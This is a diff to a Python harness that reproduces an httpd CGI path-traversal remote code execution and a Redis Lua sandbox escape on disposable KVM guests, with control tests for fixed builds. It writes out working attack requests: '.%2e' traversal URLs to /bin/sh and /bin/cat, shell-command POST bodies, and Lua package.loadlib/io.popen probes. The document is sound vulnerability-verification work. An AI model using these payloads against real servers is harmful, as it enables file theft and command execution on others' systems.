@@ -24,6 +24,7 @@ Requires scripts/kvm/prepare*.py preparation and a disposable KVM host (root
 A non-reproducing exploit records FAILED plus the recorded limitation.
 """
 
+import hashlib
 import json
 from pathlib import Path
 import platform
@@ -49,7 +50,8 @@ from prepare import DEST
 # Both daemons are buster/Ubuntu-glibc ELFs run through their STAGED loader
 # (the minimal musl guest has none): the php lane's cgi-on pattern (issue
 # #209), applied to daemon-on here.
-P2_HTTPDAEMON_ON = b"daemon-on /lib/ld-linux-x86-64.so.2 /bin/httpd -f /etc/httpd.conf"
+P2_HTTPDAEMON_ON = (b"daemon-on /lib/ld-linux-x86-64.so.2 /bin/httpd "
+                    b"-DFOREGROUND -f /etc/httpd.conf")
 P2_TCP_ON = b"tcp-on 8080"
 P2_SH = b"/cgi-bin/.%2e/.%2e/.%2e/bin/sh"
 P2_CAT = b"/cgi-bin/.%2e/.%2e/.%2e/bin/cat?"
@@ -82,10 +84,33 @@ def bounded(name, body):
     return body
 
 
+def cgi_marker_file():
+    """A CGI-shaped marker response on the host for the positive control."""
+    handle = tempfile.NamedTemporaryFile("w+b", suffix="-cgi-marker", delete=False)
+    handle.write(b"Content-Type: text/plain\r\n\r\n" + MARKER_LINE)
+    handle.close()
+    return handle.name
+
+
 def read_report(path):
     launch.require(path.is_file(), f"artifact report missing: {path} — the build"
                    " lane records X-* ledger outcomes, never silence")
     return json.loads(path.read_text())
+
+
+def image_payloads(*pairs):
+    """Digest-pinned payload manifest entries.
+
+    The guest-image builder refuses any scenario payload without an explicit
+    sha256 pin (a mutable reference cannot back an immutable executable), so
+    every payload entry carries the digest of its source bytes.
+    """
+    entries = []
+    for destination, source in pairs:
+        bytes_data = Path(source).read_bytes()
+        entries.append({"destination": destination, "source": source,
+                        "sha256": hashlib.sha256(bytes_data).hexdigest()})
+    return entries
 
 
 def pack_image(prefix, key, report, manifest):
@@ -136,12 +161,16 @@ def transaction_images_p2(key):
                     "sha256": digest_value}
                    for name, digest_value
                    in report.get("libraries", {}).items()],
-        payloads=[
-            {"destination": "etc/httpd.conf",
-             "source": str(DEST / "httpd-scenario.conf")},
-            {"destination": "bin/sh", "source": str(busybox)},
-            {"destination": "bin/cat", "source": str(busybox)},
-        ],
+        payloads=image_payloads(
+            ("etc/httpd.conf", str(DEST / "httpd-scenario.conf")),
+            ("bin/sh", str(busybox)),
+            ("bin/cat", str(busybox)),
+            # The positive control's CGI response: mod_cgi requires the
+            # script's output to START with a header block ('malformed
+            # header from script cat', run-hash of the raw-marker attempt),
+            # so the control serves a header-wrapped marker byte frame.
+            ("etc/sovereign-cgi", str(cgi_marker_file())),
+        ),
     )
     manifest["interpreter_destination"] = "bin/httpd"
     root = pack_image("p2", key, report, manifest)
@@ -166,7 +195,10 @@ def transaction_images_p3(key):
     # liblua-cjson links (redis-tools 5.0.7-2 Depends are the record).
     libraries = []
     for name, sha in report["binaries"].items():
-        if name == "redis-server":
+        # Lane diagnostics are recorded in the same dict; only the soname
+        # entries (lib*/ld-*, never "redis-server" the interpreter or
+        # "ldd_liblua_link" the ldd observation) are staged files.
+        if name == "redis-server" or name == "ldd_liblua_link":
             continue
         staged_lib = DEST / name
         launch.require(staged_lib.is_file(),
@@ -177,7 +209,12 @@ def transaction_images_p3(key):
     manifest = dict(
         interpreter=report["staged"],
         libraries=libraries,
-        payloads=[],
+        payloads=image_payloads(
+            # io.popen spawns /bin/sh: without a shell the escape chain dies
+            # at p:read with attempt-to-index (run 50027175529 ladder showed
+            # every chain piece available except the spawn).
+            ("bin/sh", str(launch.ASSETS / "image-busybox")),
+        ),
     )
     manifest["interpreter_destination"] = "bin/redis-server"
     root = pack_image("p3", key, report, manifest)
@@ -204,7 +241,37 @@ class ServiceBase(issue_017.RceTests):
             if self.probe_want in body:
                 return
             time.sleep(0.5)
-        self.fail(f"positive-control probe never served on {instance[1].principal}")
+        # The in-guest daemon died or never served: surface the bounded
+        # daemon diagnostics (liveness + captured stderr tail) instead of
+        # silence (issue #212 ladder diagnostics). The last probe reply is
+        # captured BEFORE the peek: a dead fixture must not mask the probe
+        # evidence (run 50018568770's ERROR hid it).
+        last = self.exploit(instance, self.probe)
+        try:
+            peek = self.app(instance, b"daemon-peek")
+        except Exception as error:  # the fixture may already be gone
+            peek = f"unavailable: {error}".encode()[:160]
+        # The daemon's stderr rides the serial console the harness captures
+        # per machine; surface its diagnostics lines as bounded evidence.
+        console = b""
+        try:
+            import re as _re
+            text = (launch.OUTPUT / f"{instance[0].name}.log").read_bytes()
+            keep = b"|".join([b"debug", b"AH0", b"Invalid command", b"httpd",
+                              b"Failed", b"error", b"Fatal", b"8080", b"bind",
+                              b"Permission", b"panic", b"handler",
+                              b"Sovereign", b"fixture", b"core"])
+            lines = [line for line in text.splitlines()
+                     if _re.search(b"SOVEREIGN_212 done", line) is not None
+                     or (_re.search(b"SOVEREIGN_212", line) is None
+                         and _re.search(keep, line, _re.I) and line.isascii())]
+            console = b" | ".join(line[-199:] for line in lines[-30:])[:2400]
+        except Exception:
+            pass
+        self.fail(f"positive-control probe never served on "
+                  f"{instance[1].principal}: last probe {last[0]} "
+                  f"{last[1][:900]!r} daemon-peek {peek[:160]!r} "
+                  f"daemon-console {console!r}")
 
     def sentinel(self, instance):
         return self.app(instance, b"sentinel")
@@ -214,10 +281,33 @@ class P2Base(ServiceBase):
     SUFFIX = "p2"
     daemon_on = P2_HTTPDAEMON_ON
     tcp_on = P2_TCP_ON
-    # Positive control: the aliased /bin/sh executes a plain transaction —
-    # httpd is alive and mod_cgi serving; a benign shape of the same chain.
-    probe = (b"POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: 14\r\n\r\necho app-ok2")
-    probe_want = b"app-ok2"
+    # Positive control: httpd alive and mod_cgi executing — the aliased
+    # /bin/cat reads the staged marker WITHOUT traversal. mod_cgi passes the
+    # QUERY STRING to the script as argv (split on '+', the NCSA rule the
+    # php lane relies on), so the file argument arrives as a query string;
+    # PATH_INFO is never argv ('End of script output before headers: cat',
+    # run 50103365401 console), and a POST to /cgi-bin/sh was byte-silent
+    # in runs 49997949984-50059754522.
+    # The control drives /bin/sh as a CGI so the comparison distinguishes a
+    # cat-specific artifact from the mod_cgi body path (the 128-byte
+    # header-only observations of runs 50103365401-50136281126 were the
+    # fixture's own MAX_BODY truncation; run 50230063331 proved mod_cgi
+    # relays bodies once the reply fits the wire). CGI contract details the
+    # script must satisfy: a single printf emits the header block AND the
+    # body in one write, and NO script-side Content-Length — run
+    # 50247017274's raw stamps show this cgid cut the connection after
+    # ~9 body bytes under an honest script-advertised Content-Length: 37,
+    # so the served header is Content-Type (the CGI minimum) and the body
+    # streams to EOF. The tail argument is quoted and consumed through %s:
+    # an unquoted "$o" field-splits the word into extra printf arguments
+    # (runs 50233182475/50247017274: the body was only the format's first
+    # line, 'sovereign' — the marker's first word, deterministic on both
+    # pins).
+    _sh_payload = (b'o=$(cat /etc/sovereign-image);'
+                   b'printf "Content-Type: text/plain\r\n\r\n%s" "$o"')
+    probe = (b"POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: "
+             + str(len(_sh_payload)).encode() + b"\r\n\r\n" + _sh_payload)
+    probe_want = MARKER_LINE
 
 
 class P2VulnerableTests(P2Base):
@@ -231,17 +321,26 @@ class P2VulnerableTests(P2Base):
 
     def test_traversal_disclosure_reads_a_pinned_file(self):
         # Oracle A (file disclosure): the .%2e traversal escapes the ScriptAlias
-        # and mod_cgi serves the marker file's CONTENT through busybox cat.
-        # Distinct shape from the RCE row; never counted as RCE anywhere.
+        # and mod_cgi serves a pinned file's CONTENT through busybox cat.
+        # The disclosure object is the header-wrapped /etc/sovereign-cgi frame:
+        # cat cannot emit CGI headers itself (the CGI contract, run
+        # 50230063331's 500 rows), so the staged frame starts with a header
+        # block and carries the same graded marker. Distinct shape from the
+        # RCE row AND from the non-traversal positive control; never counted
+        # as RCE anywhere.
         evidence = []
         for instance in [self.a, self.b]:
             self.enable(instance)
-            body = b"GET " + P2_CAT + b"/etc/sovereign-image HTTP/1.0\r\n\r\n"
+            body = b"GET " + P2_CAT + b"/etc/sovereign-cgi HTTP/1.0\r\n\r\n"
             status, reply = self.exploit(instance, bounded("P2 disclosure", body))
             self.assertEqual(status, b"HTTP/1.1 200 OK", "traversal disclosure failed")
             self.assertIn(MARKER_LINE, reply, "the marker content was not disclosed")
             evidence.append(dict(principal=instance[1].principal,
-                                 disclosed_file="/etc/sovereign-image",
+                                 disclosed_file="/etc/sovereign-cgi",
+                                 # the served object is the header-wrapped
+                                 # frame of the graded marker (cat emits no
+                                 # CGI headers itself); the marker line is
+                                 # the disclosed content
                                  content_prefix=MARKER_LINE.decode(), served=True))
         self.record("p2_traversal_disclosure",
                     exploit_result="SUCCEEDED", evidence=evidence,
@@ -249,7 +348,16 @@ class P2VulnerableTests(P2Base):
 
     def test_traversal_shell_writes_the_host_read_sentinel(self):
         # Oracle B (RCE): the traversal executes /bin/sh writing the sentinel on
-        # the scratch tmpfs; the control channel reads it back host-side.
+        # the scratch tmpfs; the control channel reads it back host-side. Two
+        # legs because the 128-byte transaction bound cannot fit a payload
+        # that both redirects and emits a CGI-conformant response: the write
+        # leg is deliberately header-less — /bin/sh has ALREADY executed the
+        # redirect by the time the server responds to the output; the status
+        # is a build artifact (mod_cgi answered its 500 CGI-contract error
+        # page, this cgid lane answers 200 with an empty body, run
+        # 50258542534) and is never the RCE oracle. The graded facts are the
+        # host-side sentinel and the read leg re-entering the SAME traversal
+        # shape to serve the uid frame.
         evidence = []
         for instance in [self.a, self.b]:
             self.enable(instance)
@@ -257,7 +365,14 @@ class P2VulnerableTests(P2Base):
             payload = b"id>/scratch/rce-sentinel"
             body = (b"POST " + P2_SH + b" HTTP/1.0\r\nContent-Length: "
                     + str(len(payload)).encode() + b"\r\n\r\n" + payload)
-            status, reply = self.exploit(instance, bounded("P2 RCE", body))
+            status, reply = self.exploit(instance, bounded("P2 RCE write", body))
+            self.assertIn(status, (b"HTTP/1.1 200 OK",
+                                   b"HTTP/1.1 500 Internal Server Error"),
+                          "the header-less write leg hit an unexpected status")
+            payload = (b'o=$(id);printf "Content-Type: text/plain\r\n\r\n%s" "$o"')
+            body = (b"POST " + P2_SH + b" HTTP/1.0\r\nContent-Length: "
+                    + str(len(payload)).encode() + b"\r\n\r\n" + payload)
+            status, reply = self.exploit(instance, bounded("P2 RCE read", body))
             self.assertEqual(status, b"HTTP/1.1 200 OK", "traversal RCE failed")
             self.assertIn(b"uid=", reply, "the shell command produced no output")
             sentinel = self.sentinel(instance)
@@ -282,7 +397,7 @@ class P2ControlTests(P2Base):
         for instance in [self.a, self.b]:
             self.enable(instance)
             self.assertEqual(self.sentinel(instance), b"")
-            body = b"GET " + P2_CAT + b"/etc/sovereign-image HTTP/1.0\r\n\r\n"
+            body = b"GET " + P2_CAT + b"/etc/sovereign-cgi HTTP/1.0\r\n\r\n"
             status, reply = self.exploit(instance, bounded("P2 ctl", body))
             self.assertNotIn(MARKER_LINE, reply,
                              "the complete fix must not serve traversal content")
@@ -332,6 +447,28 @@ class P3VulnerableTests(P3Base):
             self.assertIn(b"function", reply,
                           "the external library was not loaded through package.loadlib")
             status, reply = self.exploit(instance, bounded("P3 popen", P3_POPEN))
+            if b"uid=" not in reply:
+                # Bounded oracle diagnostics (issue #212 ladder): where the
+                # escape chain departs from the published PoC shape.
+                probes = (
+                    (b"package", b"EVAL 'return tostring(package)' 0\r\n"),
+                    (b"loadlib", b"EVAL 'return tostring(package.loadlib)' 0\r\n"),
+                    (b"libcall", (b"EVAL \"local l=package.loadlib('" + P3_LIBLUA
+                                  + b"','luaopen_io');return tostring(l)\" 0\r\n")),
+                    (b"popencall", (b"EVAL \"local l=package.loadlib('" + P3_LIBLUA
+                                    + b"','luaopen_io');local i=l();"
+                                      b"return tostring(i and i.popen)\" 0\r\n")),
+                )
+                observed = []
+                for name, transaction in probes:
+                    try:
+                        _, probe_reply = self.exploit(instance, bounded(
+                            f"P3 diag {name.decode()}", transaction))
+                        observed.append(f"{name.decode()}={probe_reply[:80]!r}")
+                    except Exception as error:
+                        observed.append(f"{name.decode()}=error:{error}")
+                self.fail(f"io.popen did not execute inside the service: "
+                          f"reply={reply[:160]!r} ladder=" + "; ".join(observed))
             self.assertIn(b"uid=", reply,
                           "io.popen did not execute inside the service")
             status, _ = self.exploit(instance, bounded("P3 snl", P3_SENTINEL))
